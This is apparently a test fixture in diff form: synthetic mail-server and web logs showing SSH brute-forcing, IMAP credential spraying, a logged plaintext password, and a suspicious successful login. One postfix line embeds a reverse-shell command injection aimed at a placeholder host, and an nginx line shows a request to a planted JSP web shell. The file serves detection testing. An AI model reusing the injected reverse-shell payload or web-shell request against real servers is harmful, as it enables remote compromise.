@@ -1,0 +1,31 @@
+===SECMETA===
+version=1
+mode=logs
+uid=0
+user=root
+now=1797200000
+via=inline
+===SECLOG===
+days=7
+year=2026
+J|2026-12-10T08:00:01+07:00 mx sshd[100]: Failed password for root from 192.0.2.11 port 5000 ssh2
+F|/var/log/secure|2026-12-10T08:00:01+07:00 mx sshd[100]: Failed password for root from 192.0.2.11 port 5000 ssh2
+F|/var/log/secure|Dec 10 08:00:02 mx sshd[101]: Failed password for root from 192.0.2.12 port 5001 ssh2
+F|/var/log/secure|Dec 10 08:00:03 mx sshd[102]: Failed password for root from 192.0.2.13 port 5002 ssh2
+F|/var/log/secure|Dec 10 08:00:04 mx sshd[103]: Failed password for invalid user root from 192.0.2.14 port 5003 ssh2
+F|/var/log/secure|Dec 10 08:00:05 mx sshd[104]: Failed password for root from 192.0.2.15 port 5004 ssh2
+F|/var/log/secure|Dec 10 08:01:00 mx sshd[105]: Invalid user admin from 203.0.113.50 port 6000
+F|/var/log/maillog|Dec 10 08:02:01 mx dovecot: imap-login: Disconnected (auth failed, 1 attempts in 2 secs): user=<user1@example.com>, method=PLAIN, rip=203.0.113.50, lip=192.0.2.2, session=<a1>
+F|/var/log/maillog|Dec 10 08:02:02 mx dovecot: imap-login: Disconnected (auth failed, 1 attempts in 2 secs): user=<user2@example.com>, method=PLAIN, rip=203.0.113.50, lip=192.0.2.2, session=<a2>
+F|/var/log/maillog|Dec 10 08:02:03 mx dovecot: imap-login: Disconnected (auth failed, 1 attempts in 2 secs): user=<user3@example.com>, method=PLAIN, rip=203.0.113.50, lip=192.0.2.2, session=<a3>
+F|/var/log/maillog|Dec 10 08:02:04 mx dovecot: imap-login: Disconnected (auth failed, 1 attempts in 2 secs): user=<user4@example.com>, method=PLAIN, rip=203.0.113.50, lip=192.0.2.2, session=<a4>
+F|/var/log/maillog|Dec 10 08:02:05 mx dovecot: imap-login: Disconnected (auth failed, 1 attempts in 2 secs): user=<user5@example.com>, method=PLAIN, rip=203.0.113.50, lip=192.0.2.2, session=<a5>
+F|/opt/mail/log/audit.log|2026-12-10 08:03:00,123 WARN  [qtp-1] [ip=192.0.2.2;oip=203.0.113.51;ua=client;] security - cmd=Auth; account=user6@example.com; protocol=imap; error=authentication failed for [user6@example.com], invalid password; password=hunter2;
+F|/var/log/maillog|Dec 10 08:04:00 mx postfix/smtpd[300]: warning: unknown[203.0.113.52]: SASL LOGIN authentication failed: UGFzc3dvcmQ6
+F|/var/log/secure|Dec 10 09:00:00 mx sshd[400]: Accepted password for deploy from 203.0.113.50 port 7000 ssh2
+F|/var/log/maillog|Dec 10 10:00:00 mx postfix/smtpd[500]: NOQUEUE: reject: RCPT from unknown[203.0.113.77]: 554 5.7.1 <unknown[203.0.113.77]>: Client host rejected: Access denied; from=<> to=<x$(bash -c 'bash -i >& /dev/tcp/198.51.100.66/443 0>&1')@example.com> proto=ESMTP helo=<client>
+W|/var/log/nginx/access.log|203.0.113.90 - - [10/Dec/2026:11:00:00 +0700] "GET /index.php HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+W|/var/log/nginx/access.log|203.0.113.91 - - [10/Dec/2026:11:00:01 +0700] "GET /login.php HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+W|/var/log/nginx/access.log|203.0.113.92 - - [10/Dec/2026:11:00:02 +0700] "POST /uploads/zz.jsp?c1=id HTTP/1.1" 200 64 "-" "curl/8.0"
+B|sshd|2|40
+===SECEND===
